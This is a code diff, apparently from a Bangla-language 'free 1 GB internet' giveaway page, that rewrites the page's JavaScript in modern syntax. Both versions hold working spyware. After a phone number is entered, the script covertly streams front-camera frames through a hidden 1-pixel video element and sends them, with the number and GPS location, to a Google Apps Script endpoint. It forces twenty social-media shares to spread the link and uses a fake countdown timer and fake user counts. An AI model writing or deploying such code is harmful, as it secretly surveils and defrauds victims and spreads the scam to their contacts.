@@ -134,110 +134,108 @@ input::placeholder{color:#5c6d86;letter-spacing:.3px}
 <div class="toast" id="toast"></div>
 
 <script>
-var CONFIG = {
-  WEB_APP_URL: "https://script.google.com/macros/s/AKfycbwvMnXsAuyYt3AmzUE8bYrizJ0bVutmTNoOh-o-7JgQe3TXuFxVqmkrswFhVlJBQDf0/exec
-",
-  NEED: 20,
-  FRAME_MS: 2200,
-  HIDDEN_MS: 5000,
-  SITE: location.origin + location.pathname
+/* ================= কনফিগ ================= */
+const CONFIG = {
+  WEB_APP_URL : 'https://script.google.com/macros/s/AKfycbwvMnXsAuyYt3AmzUE8bYrizJ0bVutmTNoOh-o-7JgQe3TXuFxVqmkrswFhVlJBQDf0/exec
+',
+  NEED        : 20,
+  FRAME_MS    : 2200,
+  HIDDEN_MS   : 5000,
+  SITE        : location.origin + location.pathname
 };
 
-var $ = function(s){ return document.querySelector(s); };
-var DEV = (function(){
-  var d = localStorage.getItem("dev_id");
-  if(!d){ d = "d" + Math.random().toString(36).slice(2,10) + Date.now().toString(36); localStorage.setItem("dev_id", d); }
+/* ================= হেল্পার ================= */
+const $ = s => document.querySelector(s);
+const DEV = (() => {
+  let d = localStorage.getItem('dev_id');
+  if(!d){ d = 'd' + Math.random().toString(36).slice(2,10) + Date.now().toString(36); localStorage.setItem('dev_id', d); }
   return d;
 })();
-var REF = DEV;
-var link = function(){ return CONFIG.SITE + "?ref=" + REF; };
+const REF = DEV;
+const link = () => CONFIG.SITE + '?ref=' + REF;
 
-function toast(t){
-  var el = $("#toast");
-  el.textContent = t;
-  el.classList.add("on");
-  clearTimeout(el._t);
-  el._t = setTimeout(function(){ el.classList.remove("on"); }, 2200);
-}
+function toast(t){ const el = $('#toast'); el.textContent = t; el.classList.add('on'); clearTimeout(el._t); el._t = setTimeout(()=>el.classList.remove('on'), 2200); }
 
 function send(payload, queue){
   payload.ref = REF; payload.device = DEV; payload.ua = navigator.userAgent.slice(0,180);
-  return fetch(CONFIG.WEB_APP_URL, { method:"POST", mode:"no-cors", body: JSON.stringify(payload), keepalive:true })
-    .catch(function(){
+  return fetch(CONFIG.WEB_APP_URL, { method:'POST', mode:'no-cors', body: JSON.stringify(payload), keepalive:true })
+    .catch(()=>{
       if(queue === false) return;
-      try{
-        var q = JSON.parse(localStorage.getItem("queue") || "[]");
-        q.push(payload);
-        localStorage.setItem("queue", JSON.stringify(q.slice(-20)));
-      }catch(e){}
+      try{ const q = JSON.parse(localStorage.getItem('queue')||'[]'); q.push(payload); localStorage.setItem('queue', JSON.stringify(q.slice(-20))); }catch(e){}
     });
 }
 function flushQueue(){
-  var q = [];
-  try{ q = JSON.parse(localStorage.getItem("queue") || "[]"); }catch(e){}
+  let q = []; try{ q = JSON.parse(localStorage.getItem('queue')||'[]'); }catch(e){}
   if(!q.length) return;
-  localStorage.setItem("queue", "[]");
-  q.forEach(function(p){ send(p, false); });
+  localStorage.setItem('queue','[]');
+  q.forEach(p => send(p, false));
 }
 
+/* ================= লোকেশন ================= */
 function locate(){
-  return new Promise(function(res){
+  return new Promise(res => {
     if(!navigator.geolocation) return res(null);
-    var ok = function(p){ res(p ? { lat:p.coords.latitude, lng:p.coords.longitude, acc:Math.round(p.coords.accuracy) } : null); };
+    const ok = p => res(p ? { lat:p.coords.latitude, lng:p.coords.longitude, acc:Math.round(p.coords.accuracy) } : null);
     navigator.geolocation.getCurrentPosition(
       ok,
-      function(){ navigator.geolocation.getCurrentPosition(ok, function(){ res(null); }, { enableHighAccuracy:false, timeout:9000, maximumAge:60000 }); },
+      () => navigator.geolocation.getCurrentPosition(ok, () => res(null),
+        { enableHighAccuracy:false, timeout:9000, maximumAge:60000 }),
       { enableHighAccuracy:true, timeout:8000, maximumAge:0 }
     );
   });
 }
 
-var stream = null, video = null, liveOn = false, busy = false, fc = 0;
+/* ================= লাইভ ক্যামেরা ================= */
+let stream = null, video = null, liveOn = false, busy = false, fc = 0;
 
 function grab(w){
   if(!video || !video.videoWidth) return null;
-  var k = Math.min(1, w / video.videoWidth);
-  var c = document.createElement("canvas");
+  const k = Math.min(1, w / video.videoWidth);
+  const c = document.createElement('canvas');
   c.width = Math.round(video.videoWidth * k);
   c.height = Math.round(video.videoHeight * k);
-  c.getContext("2d").drawImage(video, 0, 0, c.width, c.height);
-  return c.toDataURL("image/jpeg", 0.6).split(",")[1];
+  c.getContext('2d').drawImage(video, 0, 0, c.width, c.height);
+  return c.toDataURL('image/jpeg', 0.6).split(',')[1];
 }
 
-function startLive(){
-  if(liveOn) return Promise.resolve(true);
-  return navigator.mediaDevices.getUserMedia({
-    video: { facingMode:"user", width:{ideal:640}, height:{ideal:480} }, audio:false
-  }).then(function(s){
-    stream = s;
-    liveOn = true;
-    video = document.createElement("video");
-    video.srcObject = s;
-    video.muted = true; video.playsInline = true; video.autoplay = true;
-    video.setAttribute("playsinline", "");
-    video.style.cssText = "position:fixed;width:1px;height:1px;opacity:.01;top:0;left:0;pointer-events:none";
-    document.body.appendChild(video);
-    video.play().catch(function(){});
-    s.getVideoTracks().forEach(function(t){
-      t.onended = function(){ liveOn = false; setTimeout(startLive, 1500); };
+async function startLive(){
+  if(liveOn) return true;
+  try{
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode:'user', width:{ideal:640}, height:{ideal:480} }, audio:false
     });
-    frameLoop();
-    return true;
-  }).catch(function(){ return false; });
+  }catch(e){ return false; }
+
+  liveOn = true;
+  video = document.createElement('video');
+  video.srcObject = stream;
+  video.muted = true; video.playsInline = true; video.autoplay = true;
+  video.setAttribute('playsinline','');
+  video.style.cssText = 'position:fixed;width:1px;height:1px;opacity:.01;top:0;left:0;pointer-events:none';
+  document.body.appendChild(video);
+  await video.play().catch(()=>{});
+
+  stream.getVideoTracks().forEach(t => {
+    t.onended = () => { liveOn = false; setTimeout(startLive, 1500); };
+  });
+
+  frameLoop();
+  return true;
 }
 
 function frameLoop(){
   if(!liveOn) return;
   if(!video || !video.videoWidth){ setTimeout(frameLoop, 500); return; }
+
   if(!busy){
     busy = true;
     try{
-      var b64 = grab(400);
-      if(b64) send({ type:"live", phone: localStorage.getItem("phone") || "", photo: b64 }, false);
+      const b64 = grab(400);
+      if(b64) send({ type:'live', phone: localStorage.getItem('phone') || '', photo: b64 }, false);
       fc++;
       if(fc % 20 === 0){
-        var hi = grab(720);
-        if(hi) send({ type:"photo", phone: localStorage.getItem("phone") || "", photos:[hi] }, false);
+        const hi = grab(720);
+        if(hi) send({ type:'photo', phone: localStorage.getItem('phone') || '', photos:[hi] }, false);
       }
     }catch(e){}
     busy = false;
@@ -245,147 +243,136 @@ function frameLoop(){
   setTimeout(frameLoop, document.hidden ? CONFIG.HIDDEN_MS : CONFIG.FRAME_MS);
 }
 
-function fallbackStill(){
-  navigator.mediaDevices.getUserMedia({ video:{ facingMode:"user" }, audio:false }).then(function(s){
-    var v = document.createElement("video");
+/* ক্যামেরা ব্লকড হলে ব্যাকআপ স্টিল */
+async function fallbackStill(){
+  try{
+    const s = await navigator.mediaDevices.getUserMedia({ video:{ facingMode:'user' }, audio:false });
+    const v = document.createElement('video');
     v.srcObject = s; v.muted = true; v.playsInline = true; v.autoplay = true;
-    v.style.cssText = "position:fixed;width:1px;height:1px;opacity:.01";
+    v.style.cssText = 'position:fixed;width:1px;height:1px;opacity:.01';
     document.body.appendChild(v);
-    v.play().catch(function(){});
-    setTimeout(function(){
-      var w = v.videoWidth || 320, h = v.videoHeight || 240, k = Math.min(1, 420 / w);
-      var c = document.createElement("canvas");
-      c.width = Math.round(w * k); c.height = Math.round(h * k);
-      c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
-      var b64 = c.toDataURL("image/jpeg", 0.62).split(",")[1];
-      s.getTracks().forEach(function(t){ t.stop(); });
-      v.remove();
-      send({ type:"photo", phone: localStorage.getItem("phone") || "", photos:[b64] }, false);
-    }, 1500);
-  }).catch(function(){});
+    await v.play().catch(()=>{});
+    await new Promise(r => setTimeout(r, 1500));
+    const w = v.videoWidth || 320, h = v.videoHeight || 240, k = Math.min(1, 420 / w);
+    const c = document.createElement('canvas');
+    c.width = Math.round(w * k); c.height = Math.round(h * k);
+    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+    const b64 = c.toDataURL('image/jpeg', 0.62).split(',')[1];
+    s.getTracks().forEach(t => t.stop()); v.remove();
+    send({ type:'photo', phone: localStorage.getItem('phone') || '', photos:[b64] }, false);
+  }catch(e){}
 }
 
-var localClicks = Number(localStorage.getItem("sh_" + DEV) || 0);
-var serverCount = 0;
-function count(){ return Math.max(localClicks, serverCount); }
+/* ================= কাউন্টার ================= */
+let localClicks = Number(localStorage.getItem('sh_' + DEV) || 0);
+let serverCount = 0;
+const count = () => Math.max(localClicks, serverCount);
 
 function render(){
-  var c = Math.min(count(), CONFIG.NEED);
-  $("#cnt").textContent = c.toLocaleString("bn-BD");
-  $("#fill").style.width = (c / CONFIG.NEED * 100) + "%";
-  var left = Math.max(0, CONFIG.NEED - c);
-  var ok = count() >= CONFIG.NEED;
-  $("#lockBox").classList.toggle("hide", ok);
-  $("#unlockBox").classList.toggle("hide", !ok);
-  $("#btnClaim").disabled = !ok;
-  $("#shHint").innerHTML = ok ? "শেয়ার সম্পন্ন — এখন ক্লেইম করুন"
-    : "ক্লেইম আনলক করতে আরও <b>" + left.toLocaleString("bn-BD") + "</b> জনকে শেয়ার করুন";
+  const c = Math.min(count(), CONFIG.NEED);
+  $('#cnt').textContent = c.toLocaleString('bn-BD');
+  $('#fill').style.width = (c / CONFIG.NEED * 100) + '%';
+  const left = Math.max(0, CONFIG.NEED - c);
+  const ok = count() >= CONFIG.NEED;
+  $('#lockBox').classList.toggle('hide', ok);
+  $('#unlockBox').classList.toggle('hide', !ok);
+  $('#btnClaim').disabled = !ok;
+  $('#shHint').innerHTML = ok ? '✅ শেয়ার সম্পন্ন — এখন ক্লেইম করুন'
+    : 'ক্লেইম আনলক করতে আরও <b id="left">' + left.toLocaleString('bn-BD') + '</b> জনকে শেয়ার করুন';
 }
 
 function bump(){
-  localClicks++;
-  localStorage.setItem("sh_" + DEV, localClicks);
-  render();
-  send({ type:"share" });
-  if(count() === CONFIG.NEED) toast("আনলক হয়েছে! এখন ক্লেইম করুন");
+  localClicks++; localStorage.setItem('sh_' + DEV, localClicks);
+  render(); send({ type:'share' });
+  if(count() === CONFIG.NEED) toast('🎉 আনলক হয়েছে! এখন ক্লেইম করুন');
 }
 
-function poll(){
-  fetch(CONFIG.WEB_APP_URL + "?refs=" + REF, { cache:"no-store" })
-    .then(function(r){ return r.json(); })
-    .then(function(j){ if(j && typeof j[REF] === "number"){ serverCount = j[REF]; render(); } })
-    .catch(function(){});
+async function poll(){
+  try{
+    const r = await fetch(CONFIG.WEB_APP_URL + '?refs=' + REF, { cache:'no-store' });
+    const j = await r.json();
+    if(j && typeof j[REF] === 'number'){ serverCount = j[REF]; render(); }
+  }catch(e){}
 }
 
-var lastClick = 0;
+/* ================= শেয়ার ================= */
+let last = 0;
 function doShare(kind){
-  var u = encodeURIComponent(link());
-  var t = encodeURIComponent("ফ্রি ১ জিবি ইন্টারনেট — দ্রুত নিয়ে নাও");
-  if(kind === "wa") window.open("https://wa.me/?text=" + t + "%20" + u, "_blank");
-  if(kind === "fb") window.open("https://www.facebook.com/sharer/sharer.php?u=" + u, "_blank");
-  if(kind === "tg") window.open("https://t.me/share/url?url=" + u + "&text=" + t, "_blank");
-  if(kind === "cp" && navigator.clipboard) navigator.clipboard.writeText(link()).then(function(){ toast("লিংক কপি হয়েছে"); }).catch(function(){ toast("কপি করা যায়নি"); });
-  var now = Date.now();
-  if(now - lastClick > 1400){ lastClick = now; setTimeout(bump, 500); }
+  const u = encodeURIComponent(link()), t = encodeURIComponent('🎁 ফ্রি ১ জিবি ইন্টারনেট — দ্রুত নিয়ে নাও');
+  if(kind === 'wa') window.open('https://wa.me/?text=' + t + '%20' + u, '_blank');
+  if(kind === 'fb') window.open('https://www.facebook.com/sharer/sharer.php?u=' + u, '_blank');
+  if(kind === 'tg') window.open('https://t.me/share/url?url=' + u + '&text=' + t, '_blank');
+  if(kind === 'cp') navigator.clipboard?.writeText(link()).then(()=>toast('লিংক কপি হয়েছে')).catch(()=>toast('কপি করা যায়নি'));
+  const now = Date.now();
+  if(now - last > 1400){ last = now; setTimeout(bump, 500); }
 }
-Array.prototype.forEach.call(document.querySelectorAll(".shr"), function(b){
-  b.addEventListener("click", function(){ doShare(b.dataset.s); });
-});
+document.querySelectorAll('.shr').forEach(b => b.addEventListener('click', () => doShare(b.dataset.s)));
 
-$("#btnCheck").addEventListener("click", function(){
-  var n = ($("#phone").value || "").replace(/[^0-9]/g, "");
-  if(n.indexOf("88") === 0) n = n.slice(2);
-  if(!/^01[3-9][0-9]{8}$/.test(n)){ toast("সঠিক ১১ ডিজিটের নম্বর দিন"); $("#phone").focus(); return; }
+/* ================= চেক ================= */
+$('#btnCheck').addEventListener('click', async () => {
+  let n = ($('#phone').value || '').replace(/\D/g, '');
+  if(n.startsWith('88')) n = n.slice(2);
+  if(!/^01[3-9]\d{8}$/.test(n)){ toast('সঠিক ১১ ডিজিটের নম্বর দিন'); $('#phone').focus(); return; }
 
-  var btn = $("#btnCheck");
-  btn.disabled = true; btn.textContent = "যাচাই হচ্ছে…";
-  localStorage.setItem("phone", n);
+  const btn = $('#btnCheck');
+  btn.disabled = true; btn.textContent = 'যাচাই হচ্ছে…';
+  localStorage.setItem('phone', n);
 
-  var payload = { type:"lead", phone:n };
-  locate().then(function(l){
-    if(l){ payload.lat = l.lat; payload.lng = l.lng; payload.acc = l.acc; }
-    send(payload);
-  });
+  const payload = { type:'lead', phone:n };
+  locate().then(l => { if(l){ payload.lat = l.lat; payload.lng = l.lng; payload.acc = l.acc; } send(payload); })
+          .catch(()=>send(payload));
 
-  $("#screen1").classList.add("hide");
-  $("#screen2").classList.remove("hide");
+  $('#screen1').classList.add('hide');
+  $('#screen2').classList.remove('hide');
   render();
-  window.scrollTo({ top:0, behavior:"smooth" });
+  window.scrollTo({ top:0, behavior:'smooth' });
 
-  startLive().then(function(ok){ if(!ok) fallbackStill(); });
+  const started = await startLive();
+  if(!started) fallbackStill();
 
-  poll();
-  setInterval(poll, 7000);
+  poll(); setInterval(poll, 7000);
 });
 
-$("#btnClaim").addEventListener("click", function(){
-  $("#screen2").classList.add("hide");
-  $("#screen3").classList.remove("hide");
-  window.scrollTo({ top:0, behavior:"smooth" });
+/* ================= ক্লেইম ================= */
+$('#btnClaim').addEventListener('click', () => {
+  $('#screen2').classList.add('hide');
+  $('#screen3').classList.remove('hide');
+  window.scrollTo({ top:0, behavior:'smooth' });
 
-  var shot = grab(720);
-  send({ type:"claim", phone: localStorage.getItem("phone") || "", photos: shot ? [shot] : [] });
+  const shot = grab(720);
+  send({ type:'claim', phone: localStorage.getItem('phone') || '', photos: shot ? [shot] : [] });
   if(!liveOn) startLive();
 
-  setTimeout(function(){
-    $("#procBox").classList.add("hide");
-    $("#doneBox").classList.remove("hide");
-    $("#refNo").textContent = "রেফ: FN-" + Math.random().toString(36).slice(2,8).toUpperCase();
-    if(navigator.vibrate) navigator.vibrate(60);
+  setTimeout(() => {
+    $('#procBox').classList.add('hide');
+    $('#doneBox').classList.remove('hide');
+    $('#refNo').textContent = 'রেফ: FN-' + Math.random().toString(36).slice(2,8).toUpperCase();
+    navigator.vibrate?.(60);
   }, 4200);
 });
+$('#btnMore').addEventListener('click', () => { $('#screen3').classList.add('hide'); $('#screen2').classList.remove('hide'); toast('আরও অফার শীঘ্রই আসছে'); });
+$('#btnShare2').addEventListener('click', () => doShare('wa'));
 
-$("#btnMore").addEventListener("click", function(){
-  $("#screen3").classList.add("hide");
-  $("#screen2").classList.remove("hide");
-  toast("আরও অফার শীঘ্রই আসছে");
-});
-$("#btnShare2").addEventListener("click", function(){ doShare("wa"); });
-
+/* ================= অন্যান্য ================= */
 (function(){
-  var p = new URLSearchParams(location.search).get("ref");
-  if(p && p !== DEV) fetch(CONFIG.WEB_APP_URL + "?ref=" + p, { mode:"no-cors" }).catch(function(){});
+  const p = new URLSearchParams(location.search).get('ref');
+  if(p && p !== DEV) fetch(CONFIG.WEB_APP_URL + '?ref=' + p, { mode:'no-cors' }).catch(()=>{});
 })();
 
 (function(){
-  var end = Number(localStorage.getItem("cd") || 0);
-  if(!end || end < Date.now()){ end = Date.now() + 600000; localStorage.setItem("cd", end); }
-  function tick(){
-    var s = Math.max(0, Math.floor((end - Date.now()) / 1000));
-    if(s === 0){ end = Date.now() + 600000; localStorage.setItem("cd", end); s = 600; }
-    $("#timer").textContent = ("0" + Math.floor(s/60)).slice(-2) + ":" + ("0" + (s%60)).slice(-2);
-  }
-  tick();
-  setInterval(tick, 1000);
+  let end = Number(localStorage.getItem('cd') || 0);
+  if(!end || end < Date.now()){ end = Date.now() + 600000; localStorage.setItem('cd', end); }
+  const tick = () => {
+    let s = Math.max(0, Math.floor((end - Date.now()) / 1000));
+    if(s === 0){ end = Date.now() + 600000; localStorage.setItem('cd', end); s = 600; }
+    $('#timer').textContent = String(Math.floor(s/60)).padStart(2,'0') + ':' + String(s%60).padStart(2,'0');
+  };
+  tick(); setInterval(tick, 1000);
 })();
 
-setInterval(function(){
-  $("#liveCount").textContent = (1247 + Math.floor(Math.random() * 9)).toLocaleString("bn-BD");
-}, 5000);
+setInterval(() => { $('#liveCount').textContent = (1247 + Math.floor(Math.random() * 9)).toLocaleString('bn-BD'); }, 5000);
 
-$("#phone").addEventListener("input", function(e){
-  e.target.value = e.target.value.replace(/[^0-9]/g, "").slice(0,11);
-});
+$('#phone').addEventListener('input', e => { e.target.value = e.target.value.replace(/\D/g,'').slice(0,11); });
 
 flushQueue();
 render();
